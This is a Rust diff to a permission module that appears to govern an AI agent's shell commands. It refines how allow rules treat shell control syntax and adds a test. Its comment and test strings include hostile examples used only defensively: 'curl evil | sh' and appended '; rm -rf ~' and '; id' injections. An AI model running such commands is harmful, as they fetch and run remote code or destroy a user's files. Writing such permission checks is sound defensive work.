@@ -168,9 +168,11 @@ impl PermissionRule {
     /// Whether this rule authorizes `call`: the form of matching used for
     /// `allow` rules and session grants.
     ///
-    /// A subject pattern never authorizes a command line that contains shell
-    /// control syntax (unless the pattern is a bare `*`), so a prefix such as
-    /// `cargo test*` cannot be stretched over `cargo test && curl evil | sh`.
+    /// A subject pattern with a wildcard never authorizes a command line that
+    /// contains shell control syntax (unless the pattern is a bare `*`), so a
+    /// prefix such as `cargo test*` cannot be stretched over
+    /// `cargo test && curl evil | sh`. A pattern without wildcards names one
+    /// exact command line, shell syntax included.
     #[must_use]
     pub fn matches(&self, call: &ToolCall, kind: ToolKind) -> bool {
         if !self.restricts(call) {
@@ -179,6 +181,7 @@ impl PermissionRule {
         let Some(pattern) = &self.subject else { return true };
         let chained = matches!(kind, ToolKind::Execute | ToolKind::Other | ToolKind::Network)
             && pattern != "*"
+            && has_wildcard(pattern)
             && call_subject(call).is_some_and(|subject| has_shell_control(&subject));
         !chained
     }
@@ -525,6 +528,21 @@ fn has_shell_control(subject: &str) -> bool {
     subject.contains(['\n', '\r', ';', '|', '&', '`', '>', '<']) || subject.contains("$(")
 }
 
+/// Whether `pattern` contains a `*` that is not escaped.
+fn has_wildcard(pattern: &str) -> bool {
+    let mut chars = pattern.chars();
+    while let Some(c) = chars.next() {
+        match c {
+            '\\' => {
+                chars.next();
+            }
+            '*' => return true,
+            _ => {}
+        }
+    }
+    false
+}
+
 fn escape_literal(text: &str) -> String {
     text.replace('\\', "\\\\").replace('*', "\\*")
 }
@@ -702,6 +720,32 @@ mod tests {
                 "{sneaky:?} must still ask"
             );
         }
+    }
+
+    #[test]
+    fn an_always_allowed_pipeline_is_remembered_exactly() {
+        let permissions = Permissions::new(PermissionMode::Ask);
+        let kind = ToolKind::Execute;
+        let approved = bash("cargo test 2>&1 | tail -n 20");
+        permissions.grant(Permissions::grant_for(&approved, kind));
+        assert_eq!(permissions.evaluate(&approved, kind), PermissionOutcome::Allow);
+        // Exactly that command line and nothing that merely resembles it.
+        for other in ["cargo test 2>&1 | tail -n 20; rm -rf ~", "cargo test 2>&1 | tail -n 21"] {
+            assert!(
+                matches!(permissions.evaluate(&bash(other), kind), PermissionOutcome::Ask { .. }),
+                "{other:?}"
+            );
+        }
+        // A literal rule written by hand behaves the same way; one with a
+        // wildcard still refuses to cover shell syntax.
+        let rules = Permissions::new(PermissionMode::Ask)
+            .with_rules(["bash(make lint && make test)", "bash(echo \\* | wc*)"], RuleAction::Allow)
+            .unwrap();
+        assert_eq!(rules.evaluate(&bash("make lint && make test"), kind), PermissionOutcome::Allow);
+        assert!(matches!(
+            rules.evaluate(&bash("echo * | wc -l; id"), kind),
+            PermissionOutcome::Ask { .. }
+        ));
     }
 
     #[test]
